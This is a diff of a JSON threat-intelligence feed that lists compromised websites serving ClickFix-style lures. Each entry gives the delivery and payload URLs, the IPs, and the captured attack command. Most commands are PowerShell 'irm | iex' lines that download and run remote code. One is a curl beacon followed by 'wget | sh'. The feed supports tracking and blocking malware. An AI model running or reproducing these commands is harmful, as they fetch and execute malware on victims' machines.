@@ -1,5 +1,27 @@
 [
   {
+    "UrlDomain": "cultour-mne-kos.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "IP": [
+      "162.251.85.174"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "ReportId": "cmx4xwtx101rt0omlt2kxoc9j",
+    "ScannedAt": "2026-12-01T16:57:30.819000+00:00"
+  },
+  {
     "UrlDomain": "casos.acgeonline.org",
     "DeliveryUrl": [
       "codes-veri.beer"
@@ -16740,222 +16762,5 @@
     ],
     "ReportId": "cmwkxzsn51ha40oml7u9p2ams",
     "ScannedAt": "2026-11-17T17:04:25.556000+00:00"
-  },
-  {
-    "UrlDomain": "dawahthreads.com",
-    "DeliveryUrl": [
-      "browse-cloud.codes",
-      "base.gateway.tenderly.co"
-    ],
-    "PayloadUrl": [
-      "http://timelevel12.com/big"
-    ],
-    "IP": [
-      "144.126.194.248"
-    ],
-    "Related": [
-      {
-        "Value": "https://browse-cloud.codes/deb16e74de52341f",
-        "Type": "payload download"
-      },
-      {
-        "Value": "https://base.gateway.tenderly.co",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'browse-cloud.codes/deb16e74de52341f'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://browse-cloud.codes/deb16e74de52341f"
-    ],
-    "ReportId": "cmwkxa7s51h0n0oml0o4c58dz",
-    "ScannedAt": "2026-11-17T16:44:32.151000+00:00"
-  },
-  {
-    "UrlDomain": "shakambrigroup.com",
-    "DeliveryUrl": [
-      "browse-cloud.codes",
-      "script.google.com",
-      "script-six-tawny.vercel.app"
-    ],
-    "PayloadUrl": [
-      "https://script-six-tawny.vercel.app/lin",
-      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
-      "https://script-six-tawny.vercel.app/win"
-    ],
-    "IP": [
-      "82.112.239.130"
-    ],
-    "Related": [],
-    "Payload": "curl -sL -d \"id=b842e077-96de-48a6-a60a-ef65efe3722d&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fshakambrigroup[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-11-17T16%3A38%3A34.366Z&lastShellAt=2026-11-17T16%3A38%3A34.366Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
-    "ResolvedDownloadUrl": [
-      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
-      "https://script-six-tawny.vercel.app/lin"
-    ],
-    "ReportId": "cmwkx4azd1gvm0oml0vqhoa4u",
-    "ScannedAt": "2026-11-17T16:39:56.362000+00:00"
-  },
-  {
-    "UrlDomain": "ledsystemllc.com",
-    "DeliveryUrl": [
-      "gfisoda.biz"
-    ],
-    "PayloadUrl": [
-      "https://gfisoda.biz/clickfix/8e15947cbef29c2d"
-    ],
-    "IP": [
-      "46.242.243.10"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://gfisoda[.]biz/clickfix/8e15947cbef29c2d' -UserAgent 'WUA/1d4b60ce98' -Headers @{'X-WUA'='1d4b60ce98'})|iex",
-    "ResolvedDownloadUrl": [
-      "https://gfisoda.biz/clickfix/8e15947cbef29c2d"
-    ],
-    "ReportId": "cmwkwv0pz1gqc0omlgxi8bnwj",
-    "ScannedAt": "2026-11-17T16:32:43.152000+00:00"
-  },
-  {
-    "UrlDomain": "goyardde.com",
-    "DeliveryUrl": [
-      "browse-cloud.codes"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "188.114.96.0"
-    ],
-    "Related": [
-      {
-        "Value": "https://browse-cloud.codes/a8c0c6760a752b5e",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "irm 'browse-cloud.codes/a8c0c6760a752b5e'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://browse-cloud.codes/a8c0c6760a752b5e"
-    ],
-    "ReportId": "cmwkwqmbs1glr0omlra35kmei",
-    "ScannedAt": "2026-11-17T16:29:17.872000+00:00"
-  },
-  {
-    "UrlDomain": "estilumocr.mochileroscostarica.com",
-    "DeliveryUrl": [],
-    "PayloadUrl": [],
-    "IP": [
-      "173.254.31.164"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/cc4b6f224188/4495be-a229-4a88-ab68-d0b50dfe86b4/-/raw/main/E53-a76F-3c3D6f99 | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/cc4b6f224188/4495be-a229-4a88-ab68-d0b50dfe86b4/-/raw/main/E53-a76F-3c3D6f99"
-    ],
-    "ReportId": "cmwkwos8m1gkp0omlt4yakzjb",
-    "ScannedAt": "2026-11-17T16:27:52.213000+00:00"
-  },
-  {
-    "UrlDomain": "intelligentoverseaseducation.com",
-    "DeliveryUrl": [
-      "j7tracker.gb.net"
-    ],
-    "PayloadUrl": [
-      "https://j7tracker.gb.net/8pchkbdes5/55bbcc0972a7f52e"
-    ],
-    "IP": [
-      "162.210.96.116"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://j7tracker[.]gb[.]net/8pchkbdes5/55bbcc0972a7f52e')|iex",
-    "ResolvedDownloadUrl": [
-      "https://j7tracker.gb.net/8pchkbdes5/55bbcc0972a7f52e"
-    ],
-    "ReportId": "cmwkwogiy1gj50oml7s1qykid",
-    "ScannedAt": "2026-11-17T16:27:36.918000+00:00"
-  },
-  {
-    "UrlDomain": "keyportwarehousing.com",
-    "DeliveryUrl": [
-      "browse-cloud.codes"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "188.114.96.0"
-    ],
-    "Related": [
-      {
-        "Value": "https://browse-cloud.codes/caf5b9a1f5f14017",
-        "Type": "payload download"
-      },
-      {
-        "Value": "https://browse-cloud.codes/api.php?s=6d61d3c4f0ecf193c89fbb37ccc86999b416c0289e00584d&amp;_v=29915546",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'browse-cloud.codes/caf5b9a1f5f14017'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://browse-cloud.codes/caf5b9a1f5f14017"
-    ],
-    "ReportId": "cmwkwnzbj1gia0oml0nx35ejg",
-    "ScannedAt": "2026-11-17T16:27:14.726000+00:00"
-  },
-  {
-    "UrlDomain": "airbedcomparisons.com",
-    "DeliveryUrl": [
-      "j7tracker.gb.net"
-    ],
-    "PayloadUrl": [
-      "https://j7tracker.gb.net/8pchkbdes5/10e3132beb43e46a"
-    ],
-    "IP": [
-      "51.222.173.72"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://j7tracker[.]gb[.]net/8pchkbdes5/10e3132beb43e46a')|iex",
-    "ResolvedDownloadUrl": [
-      "https://j7tracker.gb.net/8pchkbdes5/10e3132beb43e46a"
-    ],
-    "ReportId": "cmwkwncld1gh40omlgi2ci092",
-    "ScannedAt": "2026-11-17T16:26:45.262000+00:00"
-  },
-  {
-    "UrlDomain": "articlelab.com",
-    "DeliveryUrl": [
-      "j7tracker.gb.net"
-    ],
-    "PayloadUrl": [
-      "https://j7tracker.gb.net/8pchkbdes5/96f5354b102ae253"
-    ],
-    "IP": [
-      "54.39.199.227"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://j7tracker[.]gb[.]net/8pchkbdes5/96f5354b102ae253')|iex",
-    "ResolvedDownloadUrl": [
-      "https://j7tracker.gb.net/8pchkbdes5/96f5354b102ae253"
-    ],
-    "ReportId": "cmwkwna3t1ggu0omlkh46m4jy",
-    "ScannedAt": "2026-11-17T16:26:42.080000+00:00"
-  },
-  {
-    "UrlDomain": "vybetelecom.in",
-    "DeliveryUrl": [],
-    "PayloadUrl": [],
-    "IP": [
-      "68.178.151.63"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/dsy648ajd6ff/01a1e287-8de7-700c-802a-969604d519c9/-/raw/main/01a1e287-8de7-700c-802a-9696051416d5 | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/dsy648ajd6ff/01a1e287-8de7-700c-802a-969604d519c9/-/raw/main/01a1e287-8de7-700c-802a-9696051416d5"
-    ],
-    "ReportId": "cmwkw78tg1ger0omll3675aoe",
-    "ScannedAt": "2026-11-17T16:14:13.898000+00:00"
   }
 ]
